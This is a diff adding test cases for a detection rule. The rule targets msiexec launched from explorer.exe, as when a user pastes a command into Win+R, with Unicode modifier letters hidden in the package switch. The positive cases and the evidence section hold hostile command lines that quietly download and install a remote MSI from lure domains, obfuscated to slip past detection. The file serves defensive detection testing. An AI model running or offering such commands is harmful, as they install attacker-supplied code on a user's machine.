@@ -1,0 +1,48 @@
+evidence:
+  - The user pastes the command into Win+R, so explorer.exe starts it
+  - 'msiexec.exe -Q /paᶜKᵃGe "hxxp[:]//fitrecorscs[.]help/ms-calidion"'
+  - Two letters of the package switch are Unicode modifier letters
+positives:
+  - name: command from the report
+    origin: reconstructed
+    event:
+      Image: C:\Windows\System32\msiexec.exe
+      ParentImage: C:\Windows\explorer.exe
+      CommandLine: '"C:\WINDOWS\system32\msiexec.exe" -Q /paᶜKᵃGe "http://fitrecorscs.help/ms-calidion"'
+  - name: dash switch, 32-bit msiexec as Windows spells it
+    origin: reconstructed
+    event:
+      Image: C:\Windows\SysWOW64\MsiExec.exe
+      ParentImage: C:\Windows\explorer.exe
+      CommandLine: msiexec.exe -pacᵏage https://farecosdc.help/ms-conditions -q
+negatives:
+  - name: plain remote install by an administrator
+    origin: synthetic
+    event:
+      Image: C:\Windows\System32\msiexec.exe
+      ParentImage: C:\Windows\explorer.exe
+      CommandLine: msiexec.exe /i https://intranet.example.com/agent.msi /qn
+  - name: non-ASCII character in the URL, not in a switch
+    origin: synthetic
+    event:
+      Image: C:\Windows\System32\msiexec.exe
+      ParentImage: C:\Windows\explorer.exe
+      CommandLine: msiexec.exe /i https://intranet.example.com/é.msi /qn
+  - name: local package with a non-ASCII switch
+    origin: synthetic
+    event:
+      Image: C:\Windows\System32\msiexec.exe
+      ParentImage: C:\Windows\explorer.exe
+      CommandLine: msiexec.exe /paᶜKᵃGe C:\temp\agent.msi
+  - name: same command from a software deployment agent
+    origin: synthetic
+    event:
+      Image: C:\Windows\System32\msiexec.exe
+      ParentImage: C:\Windows\CCM\CcmExec.exe
+      CommandLine: msiexec.exe -Q /paᶜKᵃGe "http://sccm.example.com/agent.msi"
+  - name: another program with a URL and a non-ASCII switch
+    origin: synthetic
+    event:
+      Image: C:\Program Files\Übersetzer\app.exe
+      ParentImage: C:\Windows\explorer.exe
+      CommandLine: app.exe /überprüfen https://intranet.example.com/
